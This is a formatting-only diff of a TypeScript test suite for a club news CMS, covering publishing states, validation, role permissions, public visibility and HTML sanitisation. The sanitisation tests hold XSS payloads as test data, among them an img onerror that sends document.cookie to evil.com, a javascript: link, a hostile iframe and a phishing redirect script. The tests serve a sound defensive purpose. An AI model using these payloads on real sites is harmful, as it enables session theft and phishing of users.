@@ -21,10 +21,7 @@ import path from 'node:path';
 
 import { createTestDatabase } from '../src/lib/db.ts';
 import { hashPassword } from '../src/lib/auth/password.ts';
-import {
-  createSessionToken,
-  setAuthDatabase,
-} from '../src/lib/auth/session.ts';
+import { createSessionToken, setAuthDatabase } from '../src/lib/auth/session.ts';
 import {
   createNews,
   getNewsById,
@@ -35,10 +32,7 @@ import {
   getPublishedNewsBySlugFromDb,
   setNewsDatabase,
 } from '../src/lib/news-repository.ts';
-import {
-  validateNewsCreateInput,
-  validateNewsUpdateInput,
-} from '../src/lib/news-validation.ts';
+import { validateNewsCreateInput, validateNewsUpdateInput } from '../src/lib/news-validation.ts';
 import { sanitizeNewsContent } from '../src/lib/news.ts';
 
 // Route handlers for integration verification
@@ -200,11 +194,7 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('publishes the article (status transitions to PUBLISHED and sets publishedAt)', () => {
-      const published = updateNews(
-        createdArticleId,
-        { status: 'PUBLISHED' },
-        testDb
-      );
+      const published = updateNews(createdArticleId, { status: 'PUBLISHED' }, testDb);
 
       assert.ok(published);
       assert.strictEqual(published.status, 'PUBLISHED');
@@ -212,11 +202,7 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('unpublishes the article (status transitions back to DRAFT for SCR-20)', () => {
-      const unpublished = updateNews(
-        createdArticleId,
-        { status: 'DRAFT' },
-        testDb
-      );
+      const unpublished = updateNews(createdArticleId, { status: 'DRAFT' }, testDb);
 
       assert.ok(unpublished);
       assert.strictEqual(unpublished.status, 'DRAFT');
@@ -310,7 +296,9 @@ describe('News & Announcements CMS Management Test Suite', () => {
 
       assert.strictEqual(result.isValid, false);
       assert.ok(result.errors.newsType);
-      assert.ok(result.errors.newsType.includes('Allowed types: NEWS, ANNOUNCEMENT, PRESS_RELEASE'));
+      assert.ok(
+        result.errors.newsType.includes('Allowed types: NEWS, ANNOUNCEMENT, PRESS_RELEASE')
+      );
     });
 
     it('rejects empty or whitespace-only body content', () => {
@@ -458,7 +446,9 @@ describe('News & Announcements CMS Management Test Suite', () => {
         },
       });
 
-      const res = await adminNewsDeleteRoute(req, { params: Promise.resolve({ id: testArticleId }) });
+      const res = await adminNewsDeleteRoute(req, {
+        params: Promise.resolve({ id: testArticleId }),
+      });
       assert.strictEqual(res.status, 403, 'EDITOR must receive 403 Forbidden when deleting news');
 
       // Verify article was NOT deleted
@@ -484,7 +474,9 @@ describe('News & Announcements CMS Management Test Suite', () => {
         },
       });
 
-      const res = await adminNewsDeleteRoute(req, { params: Promise.resolve({ id: deleteArticle.id }) });
+      const res = await adminNewsDeleteRoute(req, {
+        params: Promise.resolve({ id: deleteArticle.id }),
+      });
       assert.strictEqual(res.status, 200);
 
       const json = await res.json();
@@ -554,7 +546,11 @@ describe('News & Announcements CMS Management Test Suite', () => {
       const foundDraft = json.data.find((item) => item.id === draftArticle.id);
 
       assert.ok(foundPublished, 'Published article must be in public list');
-      assert.strictEqual(foundDraft, undefined, 'Draft article must NEVER be exposed in public list');
+      assert.strictEqual(
+        foundDraft,
+        undefined,
+        'Draft article must NEVER be exposed in public list'
+      );
     });
 
     it('public detail query for DRAFT slug returns 404 Not Found', async () => {
@@ -582,7 +578,11 @@ describe('News & Announcements CMS Management Test Suite', () => {
       const resAfter = await publicNewsBySlugRoute(reqAfter, {
         params: Promise.resolve({ slug: publishedArticle.slug }),
       });
-      assert.strictEqual(resAfter.status, 404, 'Unpublished item must immediately return 404 to public');
+      assert.strictEqual(
+        resAfter.status,
+        404,
+        'Unpublished item must immediately return 404 to public'
+      );
 
       // Restore for cleanup
       updateNews(publishedArticle.id, { status: 'PUBLISHED' }, testDb);
@@ -608,7 +608,8 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('disarms onerror and onload attributes on image and media elements', () => {
-      const vector = '<img src="missing.jpg" onerror="fetch(\'http://evil.com/cookie?c=\' + document.cookie)" /><svg onload=alert(1)>';
+      const vector =
+        '<img src="missing.jpg" onerror="fetch(\'http://evil.com/cookie?c=\' + document.cookie)" /><svg onload=alert(1)>';
       const sanitized = sanitizeNewsContent(vector);
 
       assert.strictEqual(sanitized.includes('onerror='), false);
@@ -617,7 +618,8 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('disarms javascript: pseudoprotocol URLs in hyperlinks', () => {
-      const linkVector = '<a href="javascript:alert(\'pwned\')">Click to register for medical camp</a>';
+      const linkVector =
+        '<a href="javascript:alert(\'pwned\')">Click to register for medical camp</a>';
       const sanitized = sanitizeNewsContent(linkVector);
 
       assert.strictEqual(sanitized.includes('javascript:'), false);
@@ -626,7 +628,8 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('strips embedded iframes and dangerous active objects', () => {
-      const iframeVector = '<p>Legit article</p><iframe src="http://malicious-site.example/login"></iframe>';
+      const iframeVector =
+        '<p>Legit article</p><iframe src="http://malicious-site.example/login"></iframe>';
       const sanitized = sanitizeNewsContent(iframeVector);
 
       assert.strictEqual(sanitized.includes('<iframe'), false);
@@ -634,7 +637,8 @@ describe('News & Announcements CMS Management Test Suite', () => {
     });
 
     it('stores sanitized content in SQLite database when created via API', async () => {
-      const xssPayload = '<p>Community Notice</p><script>window.location="http://phishing.site"</script>';
+      const xssPayload =
+        '<p>Community Notice</p><script>window.location="http://phishing.site"</script>';
 
       const req = new Request('http://localhost:3000/api/admin/news', {
         method: 'POST',
@@ -676,7 +680,10 @@ describe('News & Announcements CMS Management Test Suite', () => {
   describe('AC6: CMS Admin UI Verification (Screens & Modals)', () => {
     it('SCR-07: News list screen source exists and includes table, filter tabs, and new article button', () => {
       const listPagePath = path.join(process.cwd(), 'src/app/admin/news/page.tsx');
-      assert.ok(fs.existsSync(listPagePath), 'News list page must exist at src/app/admin/news/page.tsx');
+      assert.ok(
+        fs.existsSync(listPagePath),
+        'News list page must exist at src/app/admin/news/page.tsx'
+      );
 
       const content = fs.readFileSync(listPagePath, 'utf8');
       assert.ok(content.includes('Club News & Announcements'));
@@ -689,7 +696,10 @@ describe('News & Announcements CMS Management Test Suite', () => {
 
     it('SCR-08: News create screen source exists and includes validation, pin toggle, and publish action', () => {
       const createPagePath = path.join(process.cwd(), 'src/app/admin/news/create/page.tsx');
-      assert.ok(fs.existsSync(createPagePath), 'Create page must exist at src/app/admin/news/create/page.tsx');
+      assert.ok(
+        fs.existsSync(createPagePath),
+        'Create page must exist at src/app/admin/news/create/page.tsx'
+      );
 
       const content = fs.readFileSync(createPagePath, 'utf8');
       assert.ok(content.includes('Create New Article or Announcement'));
@@ -701,7 +711,10 @@ describe('News & Announcements CMS Management Test Suite', () => {
 
     it('SCR-09: News edit screen source exists and includes unpublish, delete, and save actions', () => {
       const editPagePath = path.join(process.cwd(), 'src/app/admin/news/[id]/edit/page.tsx');
-      assert.ok(fs.existsSync(editPagePath), 'Edit page must exist at src/app/admin/news/[id]/edit/page.tsx');
+      assert.ok(
+        fs.existsSync(editPagePath),
+        'Edit page must exist at src/app/admin/news/[id]/edit/page.tsx'
+      );
 
       const content = fs.readFileSync(editPagePath, 'utf8');
       assert.ok(content.includes('Edit News Article'));
@@ -711,7 +724,10 @@ describe('News & Announcements CMS Management Test Suite', () => {
 
     it('SCR-10: News detail screen source exists and includes metadata, preview, and safe rendering', () => {
       const detailPagePath = path.join(process.cwd(), 'src/app/admin/news/[id]/page.tsx');
-      assert.ok(fs.existsSync(detailPagePath), 'Detail page must exist at src/app/admin/news/[id]/page.tsx');
+      assert.ok(
+        fs.existsSync(detailPagePath),
+        'Detail page must exist at src/app/admin/news/[id]/page.tsx'
+      );
 
       const content = fs.readFileSync(detailPagePath, 'utf8');
       assert.ok(content.includes('News Details & Preview'));
@@ -722,7 +738,10 @@ describe('News & Announcements CMS Management Test Suite', () => {
 
     it('SCR-19 & SCR-20: Confirmation modals exist with explicit consequence explanations', () => {
       const modalsPath = path.join(process.cwd(), 'src/components/admin/NewsModals.tsx');
-      assert.ok(fs.existsSync(modalsPath), 'NewsModals must exist at src/components/admin/NewsModals.tsx');
+      assert.ok(
+        fs.existsSync(modalsPath),
+        'NewsModals must exist at src/components/admin/NewsModals.tsx'
+      );
 
       const content = fs.readFileSync(modalsPath, 'utf8');
       // SCR-19
